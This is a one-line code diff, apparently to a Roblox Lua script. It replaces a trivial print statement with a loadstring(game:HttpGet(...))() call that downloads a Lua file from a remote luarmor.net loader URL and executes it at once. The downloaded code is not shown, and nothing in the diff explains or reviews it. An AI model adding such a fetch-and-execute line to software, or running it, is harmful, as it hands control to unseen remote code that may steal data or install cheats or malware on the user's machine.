@@ -1,1 +1,1 @@
-Print(243)
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/3f62d7aaa8a84c46cfa17d7f4ca7eb07.lua"))()
